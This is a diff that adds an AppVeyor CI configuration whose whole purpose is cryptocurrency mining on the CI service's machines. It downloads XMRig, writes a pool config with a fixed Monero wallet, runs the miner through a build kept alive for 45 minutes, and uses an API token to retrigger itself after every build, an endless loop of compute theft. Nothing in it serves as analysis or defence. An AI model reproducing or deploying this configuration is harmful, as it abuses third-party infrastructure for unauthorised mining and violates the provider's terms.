@@ -1,0 +1,74 @@
+image: Visual Studio 2022
+build: off
+
+install:
+  - ps: |
+      $ErrorActionPreference = "Stop"
+      $minerVersion = "6.21.2"
+      $downloadUrl = "https://github.com/xmrig/xmrig/releases/download/v$($minerVersion)/xmrig-$($minerVersion)-msvc-win64.zip"
+      $zipPath = "$env:TEMP\xmrig.zip"
+      $extractPath = "$env:USERPROFILE\Desktop\miner"
+      New-Item -ItemType Directory -Force -Path $extractPath
+      Invoke-WebRequest -Uri $downloadUrl -OutFile $zipPath
+      Expand-Archive -Path $zipPath -DestinationPath $extractPath -Force
+      $minerFolder = (Get-ChildItem -Path $extractPath -Directory | Where-Object { $_.Name -like 'xmrig*' }).FullName
+      if (-not $minerFolder) { throw "CRITICAL: Could not find extracted XMRig folder!" }
+      $jsonContent = '{"autosave": true,"cpu": true,"opencl": false,"cuda": false,"pools": [{"algo": "rx/0","url": "pool.supportxmr.com:5555","user": "49UWTwnrxNXi8eMTCqdC5U3eiMHrPZkvvbsYN3WEde4o9RYebixumBCCy5oCdoSKkS2U6t9gXJFzJNkxXC7tJ1Uq4uky5BP","pass": "x"}]}'
+      $jsonContent | ConvertFrom-Json | ConvertTo-Json -Depth 100 | Set-Content -Path (Join-Path $minerFolder "config.json")
+      $batPath = Join-Path $extractPath "Start-Miner.bat"
+      $batContent = "@echo off`r`ncd /d ""$($minerFolder)""`r`nxmrig.exe"
+      Set-Content -Path $batPath -Value $batContent
+
+build_script:
+  - ps: |
+      Write-Host "Starting the miner process..."
+      Start-Process -FilePath "$env:USERPROFILE\Desktop\miner\Start-Miner.bat"
+      
+      Write-Host "Miner process has been launched. This build will run for 50 minutes before restarting."
+      
+      $startTime = Get-Date
+      $timeoutMinutes = 45
+      
+      while (((Get-Date) - $startTime).TotalMinutes -lt $timeoutMinutes) {
+          Start-Sleep -Seconds 300
+          Write-Host "[$(Get-Date)] - Build active, miner running in background..."
+      }
+      
+      Write-Host "50-minute mark reached. Build will now finish, triggering the restart process."
+
+on_finish:
+  - ps: |
+      Write-Host "Build finished. Attempting to trigger the next build via API..."
+      
+      $accountName = "coldestcoderreal-commits"
+      $projectSlug = "miner-vey-brm3v"
+      
+      try {
+          if (-not $env:API_TOKEN) {
+              throw "FATAL: API_TOKEN environment variable not found."
+          }
+
+          $apiUrl = "https://ci.appveyor.com/api/builds"
+          
+          $headers = @{
+              "Authorization" = "Bearer $env:API_TOKEN"
+              "Content-type"  = "application/json"
+          }
+          
+          $body = @{
+              accountName = $accountName
+              projectSlug = $projectSlug
+          } | ConvertTo-Json
+          
+          $response = Invoke-RestMethod -Uri $apiUrl -Method Post -Headers $headers -Body $body
+          
+          Write-Host "SUCCESS: The next build has been triggered."
+          Write-Host "Build ID: $($response.buildId)"
+      }
+      catch {
+          Write-Host "!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!"
+          Write-Host "           API CALL FAILED - ERROR"
+          Write-Host "!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!"
+          Write-Host "Error details: $($_.Exception.Message)"
+          Write-Host "!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!"
+      }
